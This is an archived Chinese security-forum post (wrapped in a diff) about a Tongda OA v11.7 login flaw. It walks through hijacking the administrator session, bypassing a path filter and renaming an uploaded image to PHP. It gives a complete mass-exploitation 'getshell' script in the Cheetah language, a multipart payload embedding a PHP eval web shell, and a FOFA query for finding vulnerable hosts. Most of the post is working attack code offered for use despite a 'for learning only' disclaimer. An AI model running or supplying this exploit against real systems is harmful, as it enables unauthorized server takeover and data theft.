@@ -1,0 +1,401 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>通达OA v11.7 在线用户登录漏洞复现(附带一键getshell脚本)(Cheetah语言初现)</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>通达OA v11.7 在线用户登录漏洞复现(附带一键getshell脚本)(Cheetah语言初现)</h1>
+
+<div class="meta">
+
+作者：k4jar
+
+<br>
+
+发布时间：2021-03-10 11:44:09
+
+<br>
+
+浏览：22725
+
+&nbsp;&nbsp;
+
+评论：7
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">通达OA v11.7 在线用户登录漏洞复现(附带一键getshell脚本)(Cheetah语言初现)</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2021-03-10 11:44:09</span>
+<span class="meta_comments"><a href="articles-59948.html#comments">7</a></span>
+                        <span class="meta_author"><a href="members-profile-13065.html" title="k4jar" rel="author" class="article-meta-data"><i class="fa fa-user"></i>k4jar</a></span>
+                        <span class="meta_eyes">22725</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font size="6">通达OA v11.7 在线用户登录漏洞复现（附带一键getshell脚本）</font><br>
+<font color="Red">在文章的顶部先说明，本文章所介绍的内容以及所附带的脚本仅供学习，如果存在有牟利行为，个人负责！！！<br>
+<br>
+仅用于学习娱乐，切勿用于非法用途!<br>
+<br>
+请于下载后24小时内删除，使用者承担所有法律责任!<br>
+<br>
+一个类似于越权的漏洞，但是利用的方式确实比较特殊</font><br>
+<font size="6">访问漏洞页面获取phpsession</font><div id="code0"><pre><code>http://x.x.x.x/mobile/auth_mobi.php?isAvatar=1&amp;uid=1&amp;P_VER=0</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/210310111850ab686af8155bcf.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/210310111850ab686af8155bcf.jpg" class="size-full visible animated" width="480px"></a></div><br>
+可以看到我们已经获取到了phpsession，这个时候我们就可以访问他的后台页面了，但是如果页面显示RELOGIN说明存在漏洞但是管理员现在不在线，所以需要等他在线。<br>
+<font size="6"> 访问后台页面：</font><div id="code1"><pre><code>http://x.x.x.x/general/</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/210310111842adca3e378b30fd.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/210310111842adca3e378b30fd.jpg" class="size-full visible animated" width="480px"></a></div><br>
+ <font size="6">查看本地的绝对路径</font><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/2103101118d7eb74582b6249e0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/2103101118d7eb74582b6249e0.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<font size="6">新建一个附件目录</font><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/210310111840989d549b4191f3.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/210310111840989d549b4191f3.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/210310111867e4b8166ce507e7.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/210310111867e4b8166ce507e7.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这里需要注意：我们要添加一个路径为系统目录后面跟上webroot，但是webroot会被过滤，但是他没有检查大小写，所以我们改为Webroot就可以轻松绕过。<br>
+<font size="6">添加图片目录</font><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/210310111807f6d6a34719df40.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/210310111807f6d6a34719df40.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/21031011188aa4f158d0848a2b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/21031011188aa4f158d0848a2b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这里唯一需要注意的是我们需要将发布范围里添加一个系统管理员，这样子才可以，路径的话呢还是webroot那个路径。<br>
+<font size="6">上传木马</font><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/21031011181cd26f47464abde2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/21031011181cd26f47464abde2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+然后我们添加一个文件，也就是我们的shell<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/2103101118f5e725622131f8cf.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/2103101118f5e725622131f8cf.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这里需要注意的是，我们需要将我们的木马改为jpg后缀的，要不路径无法查看。<br>
+<font size="6">查看木马路径</font><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/210310111866d2c5a4896f0d6a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/210310111866d2c5a4896f0d6a.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/2103101119e0d4152a4399f0d2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/2103101119e0d4152a4399f0d2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这个时候记住这个文件名称，这个路径是固定的就是file_folder/2013下面就是我们的木马。<br>
+<font size="6">修改木马后缀</font><br>
+回到我们之前的上传页面，然后点击编辑。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/2103101119415d11b9b54f7855.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/2103101119415d11b9b54f7855.jpg" class="size-full visible animated" width="480px"></a></div><br>
+鼠标放到我们木马上面，然后点击重命名。<br>
+<br>
+我们会打开一个新的tab页面，我们使用火狐进行抓包：<br>
+<br>
+先随便改个名字，点击保存，然后会拦截到一个post封包。<br>
+<br>
+数据包格式大概是这个样子：<div id="code2"><pre><code>NEW_FILE_NAME=166&amp;CONTENT_ID=118&amp;FILE_SORT=2&amp;ATTACHMENT_ID=2925%402103_1578257970&amp;ATTACHMENT_NAME_POSTFIX=jpg&amp;ATTACHMENT_NAME=2.jpg&amp;FIRST_ATTACHMENT_NAME=2&amp;FILE_NAME_OLD=2.jpg</code></pre></div>这个时候我们就需要修改ATTACHMENT_NAME_POSTFIX属性为php.（注意后面有个.）<br>
+然后重放这个数据包，就可以看到修改成功。<br>
+<font size="6">拼接木马路径</font><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/2103101119176c7874c74a0c8f.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/2103101119176c7874c74a0c8f.jpg" class="size-full visible animated" width="480px"></a></div><br>
+可以看到我们修改成功。<br>
+<br>
+然后找到之前的文件名，然后将我们上传的原始的文件名(2.jpg)改为(166.php)，这个是根据你上传的路径以及改的名称来定的，然后路径的话呢还是file_folder/2013，我们就可以访问到我们的马子了。<br>
+<font size="6">一键GetShell脚本</font><br>
+脚本代码:<div id="code3"><pre><code>#define payload = /mobile/auth_mobi.php?isAvatar=1&amp;uid=1&amp;P_VER=0<br>
+#define yinhao = "<br>
+#define Rootre = &lt;td nowrap class="TableData"&gt;(.*?)&lt;/td&gt;<br>
+#define contentidre = "TableLine1" index="(.*?)" &gt;<br>
+#define attachmentidre = ATTACHMENT_ID_OLD" value="(.*?),"<br>
+#define shellpathre = alt="(.*?)" node-image-tips<br>
+function GetCookie(url){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;res = HttpGet(url.payload,"User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:86.0) Gecko/20100101 Firefox/86.0");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(StrFindStr(res[1],"PHPSESSID",0) == "-1"){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return "";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;PHPSESSID = GettextMiddle(res[1],"PHPSESSID=",";");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return PHPSESSID;<br>
+}<br>
+function JudgeOK(url,Cookie){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;res = HttpGet(url."/general/",Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(StrFindStr(res[0],"/static/js/ba/agent.js",0) == "-1"){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return "0";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return "1";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+<br>
+}<br>
+function GetRoot(content){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;list = StrRe(content,Rootre);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;num = GetArrayNum(list);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;num = num/2;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;i = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while(i&lt;num){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if(StrFindStr(list[ToInt(i*2+1)],":\",0) != "-1"){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return list[ToInt(i*2+1)];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; i = i+1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return "";<br>
+}<br>
+function GetWebRoot(url,Cookie){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;res = HttpGet(url."/general/system/reg_view/",Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return GetRoot(res[0]);<br>
+}<br>
+function AddPath(url,Root,Cookie){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return HttpPost(url."/general/system/attachment/position/add.php","POS_ID=166&amp;POS_NAME=166&amp;POS_PATH=".URLEncode(Root."\WebRoot")."&amp;IS_ACTIVE=on",Cookie);<br>
+}<br>
+function AddImgPath(url,Root,Cookie){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return HttpPost(url."/general/system/picture/new/submit.php","TO_ID=&amp;TO_NAME=&amp;PRIV_ID=&amp;PRIV_NAME=&amp;COPY_TO_ID=admin%2C&amp;COPY_TO_NAME=%CF%B5%CD%B3%B9%DC%C0%ED%D4%B1%2C&amp;PIC_NAME=test&amp;PIC_PATH=".URLEncode(Root."\webRoot")."&amp;ROW_PIC=5&amp;ROW_PIC_NUM=7",Cookie);<br>
+}<br>
+function PushImg(url,Content,Cookie){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return HttpPost(url."/general/file_folder/new/submit.php",Content,Cookie.StrRN()."Content-Type: multipart/form-data; boundary=---------------------------33072116513621237124579432636");<br>
+}<br>
+function GetPICID(url,Cookie){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;res = HttpGet(url."/general/picture/tree.php?CUR_DIR=&amp;PIC_ID=&amp;_=1615284234507",Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return GettextMiddle(res[0],"&amp;PIC_ID=",yinhao);<br>
+}<br>
+function GetImg(url,Root,Cookie){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;res = HttpGet(url."/general/picture/picture_view.php?SUB_DIR=2103&amp;PIC_ID=".GetPICID(url,Cookie)."&amp;CUR_DIR=".URLEncode(StrReplace(Root,"\\","/"))."%2Fwebroot%2Ffile_folder%2F2103",Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;list = StrRe(res[0],shellpathre);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;num = GetArrayNum(list);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;num = num/2;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;i = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while(i&lt;num){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if(StrFindStr(list[ToInt(i*2+1)],"1.jpg",0) != "-1"){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return list[ToInt(i*2+1)];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; i = i+1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return "";<br>
+}<br>
+function ChangeImgName(url,CONTENT,ATTACHMENT,Cookie){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return HttpPost(url."/general/file_folder/rename_submit.php","NEW_FILE_NAME=166&amp;CONTENT_ID=".CONTENT."&amp;FILE_SORT=2&amp;ATTACHMENT_ID=".URLEncode(ATTACHMENT)."&amp;ATTACHMENT_NAME_POSTFIX=php.&amp;ATTACHMENT_NAME=1.jpg&amp;FIRST_ATTACHMENT_NAME=1&amp;FILE_NAME_OLD=1.jpg",Cookie);<br>
+}<br>
+function GetCONTENTID(url,Cookie){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;res = HttpGet(url."/general/file_folder/folder.php?FILE_SORT=2&amp;SORT_ID=0",Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;list = StrRe(res[0],contentidre);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(GetArrayNum(list) &gt;= 2){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return list[1];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return "";<br>
+}<br>
+function GetATTACHMENTID(url,CONTENTID,Cookie){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;res = HttpGet(url."/general/file_folder/edit.php?FILE_SORT=2&amp;SORT_ID=0&amp;CONTENT_ID=".CONTENTID."&amp;start=0",Cookie.StrRN()."Referer: ".url."/general/file_folder/folder.php?FILE_SORT=2&amp;SORT_ID=0");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;list = StrRe(res[0],attachmentidre);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(GetArrayNum(list) &gt;= 2){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return list[1];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return "";<br>
+}<br>
+function GetShell(url){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;PHPSESSID = GetCookie(url);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(PHPSESSID == ""){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return "";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Cookie = "Cookie: PHPSESSID=".PHPSESSID.";".StrRN()."User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:86.0) Gecko/20100101 Firefox/86.0";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(JudgeOK(url,Cookie)=="1"){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; WebRoot = GetWebRoot(url,Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; AddPath(url,WebRoot,Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; AddImgPath(url,WebRoot,Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ShellPost = ReadFile("script\综合漏洞\OAShell.txt");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; PushImg(url,ShellPost,Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; path = GetImg(url,WebRoot,Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; CONTENTID = GetCONTENTID(url,Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ATTACHMENTID=GetATTACHMENTID(url,CONTENTID,Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ChangeImgName(url,CONTENTID,ATTACHMENTID,Cookie);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; realshellpath = url."/file_folder/2103/".StrReplace(path,"1.jpg","166.php");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print("Shell路径:",realshellpath,"密码:test");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return "";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+}<br>
+function main(args){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print("请输入要要检测的列表文件:");&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;list = StrSplit(ReadFile(input()),StrRN());<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;i = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;num = GetArrayNum(list);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while(i &lt; num){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; url=list[ToInt(i)];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; print("当前检测的连接:".url);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; GetShell(url);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; i=i+1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print("检测完毕");<br>
+}</code></pre></div>OAShell.txt：<div id="code4"><pre><code>-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="SUBJECT"<br>
+<br>
+166.jpg<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="CONTENT_NO"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="TD_HTML_EDITOR_CONTENT"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="KEYWORD"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="NEW_NAME"<br>
+<br>
+ÐÂ½¨ÎÄµµ<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="NEW_TYPE"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="ATTACHMENT_1"; filename=""<br>
+Content-Type: application/octet-stream<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="ATTACH_NAME"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="ATTACH_DIR"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="DISK_ID"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="ATTACHMENT_1000"; filename=""<br>
+Content-Type: application/octet-stream<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="ATTACHMENT_DESC"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="CONTENT_ID"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="OP"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="PD"<br>
+<br>
+1<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="SORT_ID"<br>
+<br>
+0<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="ATTACHMENT_ID_OLD"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="ATTACHMENT_NAME_OLD"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="FILE_SORT"<br>
+<br>
+2<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="USE_CAPACITY"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="USE_CAPACITY_SIZE"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="SHARE_USER"<br>
+<br>
+<br>
+-----------------------------33072116513621237124579432636<br>
+Content-Disposition: form-data; name="ATTACHMENT_0"; filename="1.jpg"<br>
+Content-Type: image/jpeg<br>
+<br>
+&lt;?php @eval($_POST['test']); ?&gt;<br>
+-----------------------------33072116513621237124579432636--</code></pre></div>放一张例子截图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2103/210310111935d42fce53163c72.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2103/210310111935d42fce53163c72.jpg" class="size-full visible animated" width="480px"></a></div><br>
+附一个fofa语句：<div id="code5"><pre><code>app="TDXK-通达OA"</code></pre></div>附Cheetah脚本语言下载地址：<br>
+<a href="https://github.com/Wker666/Demo" target="_blank">https://github.com/Wker666/Demo</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/30/65_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13065.html"><span>k4jar</span></a><span class="posts">10篇文章</span><span class="posts">77篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
